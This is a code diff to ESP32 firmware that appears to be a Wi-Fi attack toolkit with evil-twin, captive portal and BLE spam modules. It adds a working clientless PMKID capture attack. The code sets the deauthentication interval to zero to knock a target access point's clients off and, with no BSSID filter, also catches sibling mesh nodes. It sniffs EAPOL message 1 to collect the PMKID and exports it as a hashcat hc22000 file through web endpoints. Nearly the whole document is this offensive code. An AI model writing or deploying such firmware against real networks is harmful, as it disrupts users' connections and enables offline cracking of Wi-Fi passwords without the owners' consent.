@@ -23,6 +23,7 @@
 #include "portal.h"
 #include "ble_ops.h"
 #include "eviltwin.h"
+#include "pmkid.h"
 #include "esp_wifi.h"
 #include "esp_wifi_ap_get_sta_list.h"
 
@@ -91,6 +92,83 @@ static String stationMacForIp(const IPAddress& ip) {
       if (ml.sta[i].ip.addr == (uint32_t)ip) return macToStr(ml.sta[i].mac);
   }
   return String("00:00:00:00:00:00");
+}
+
+// ---- clientless PMKID capture ----
+// Promiscuous-sniff the target AP's EAPOL message 1 (which carries the PMKID on
+// PMKID-caching APs) while deauthing its clients so they re-associate and the AP
+// re-emits M1. We hear the AP's M1 reliably, so this is far more dependable than
+// full-handshake capture. Deauth auto-stops the moment a PMKID is captured.
+#define PMKID_WINDOW_MS 75000UL          // aggressive-deauth window, then release the channel
+static bool     s_pmkidOn = false;
+static String   s_pmkidSsid, s_pmkidBssid;
+static uint8_t  s_pmkidCh = 1;
+static uint32_t s_pmkidUntil = 0;
+
+static void pmkidSnifferCb(void* buf, wifi_promiscuous_pkt_type_t) {
+  auto* p = (wifi_promiscuous_pkt_t*)buf;
+  pmkidFeed(p->payload, p->rx_ctrl.sig_len);
+}
+
+static bool pmkidStart(const String& bssid, const String& ssid, uint8_t ch) {
+  uint8_t mac[6];
+  if (!parseMac(bssid, mac)) return false;
+  if (ch == 0 || ch > 14) return false;
+  if (ssid.length() == 0 || ssid.length() > 32) return false;
+  etStop();                                    // don't fight the evil-twin for the radio
+  snifferStop();                               // release any general-sniffer promiscuous cb
+  s_pmkidSsid = ssid; s_pmkidBssid = bssid; s_pmkidCh = ch;
+  pmkidReset();
+  // No BSSID filter: on a mesh the deauthed client may re-associate to a SIBLING
+  // node (same SSID, different BSSID), whose M1 still yields a valid PMKID. The
+  // captured record carries the real AP MAC, so the operator sees which node.
+  pmkidSetTarget(nullptr);
+  esp_wifi_set_promiscuous(false);
+  esp_wifi_set_promiscuous_rx_cb(pmkidSnifferCb);
+  esp_wifi_set_promiscuous(true);
+  esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
+  deauthSetInterval(0);                          // aggressive: force many re-associations so the
+  deauthStart(bssid, ch, "", 0);                // AP re-emits M1 (this is what generates PMKIDs)
+  s_pmkidUntil = millis() + PMKID_WINDOW_MS;
+  s_pmkidOn = true;
+  return true;
+}
+
+static void pmkidStop() {
+  if (!s_pmkidOn) return;
+  deauthStop();
+  deauthSetInterval(100);
+  esp_wifi_set_promiscuous(false);
+  esp_wifi_set_channel(AP_CHANNEL, WIFI_SECOND_CHAN_NONE);
+  s_pmkidOn = false;
+}
+
+static void pmkidTick() {
+  if (!s_pmkidOn) return;
+  // Stop the aggressive deauth the instant a PMKID is caught, or when the window
+  // ends — either way the channel is released so the control panel becomes
+  // reachable again. Promiscuous stays on so a late M1 can still be parsed.
+  if ((pmkidHave() || (s_pmkidUntil && millis() > s_pmkidUntil)) && deauthRunning())
+    deauthStop();
+}
+
+static String pmkidStatusJson() {
+  String o = "{";
+  o += "\"running\":" + String(s_pmkidOn ? "true" : "false") + ",";
+  o += "\"ssid\":\"" + s_pmkidSsid + "\",";
+  o += "\"bssid\":\"" + s_pmkidBssid + "\",";
+  o += "\"ch\":" + String(s_pmkidCh) + ",";
+  o += "\"m1seen\":" + String(pmkidM1Seen()) + ",";
+  o += "\"captured\":" + String(pmkidHave() ? "true" : "false");
+  if (pmkidHave()) {
+    const PmkidCap& c = pmkidGet();
+    char h[33]; for (int i = 0; i < 16; i++) sprintf(h + 2 * i, "%02x", c.pmkid[i]);
+    o += ",\"pmkid\":\"" + String(h) + "\"";
+    o += ",\"ap\":\"" + macToStr(c.apMac) + "\"";
+    o += ",\"sta\":\"" + macToStr(c.staMac) + "\"";
+  }
+  o += "}";
+  return o;
 }
 
 static void setupRoutes() {
@@ -199,6 +277,21 @@ static void setupRoutes() {
   server.on("/api/eviltwin/stop", HTTP_GET, [](AsyncWebServerRequest* r){ etStop(); ok(r); });
   server.on("/api/eviltwin/status", HTTP_GET, [](AsyncWebServerRequest* r){ sendJson(r, etStatusJson()); });
 
+  // ---- clientless PMKID ----
+  server.on("/api/pmkid/start", HTTP_GET, [](AsyncWebServerRequest* r){
+    bool good = pmkidStart(qp(r,"bssid"), qp(r,"ssid"), qp(r,"ch","0").toInt());
+    ok(r, good);
+  });
+  server.on("/api/pmkid/stop", HTTP_GET, [](AsyncWebServerRequest* r){ pmkidStop(); ok(r); });
+  server.on("/api/pmkid/export.hc22000", HTTP_GET, [](AsyncWebServerRequest* r){
+    static uint8_t buf[256];
+    size_t n = pmkidHc22000(s_pmkidSsid.c_str(), buf, sizeof(buf));
+    AsyncWebServerResponse* res = r->beginResponse(200, "text/plain", buf, n);
+    res->addHeader("Content-Disposition", "attachment; filename=pmkid.hc22000");
+    r->send(res);
+  });
+  server.on("/api/pmkid/status", HTTP_GET, [](AsyncWebServerRequest* r){ sendJson(r, pmkidStatusJson()); });
+
   // ---- captive-portal catch-all ----
   server.onNotFound([](AsyncWebServerRequest* r){
     if (portalRunning()) r->send(200, "text/html", portalPageRendered());
@@ -234,6 +327,7 @@ void loop() {
   portalTick();   // captive DNS
   bleTick();      // BLE spam cycling
   etTick();       // evil-twin phase state machine
+  pmkidTick();    // stop deauth once a PMKID is captured
   delay(5);
 }
 #endif // PIO_UNIT_TESTING
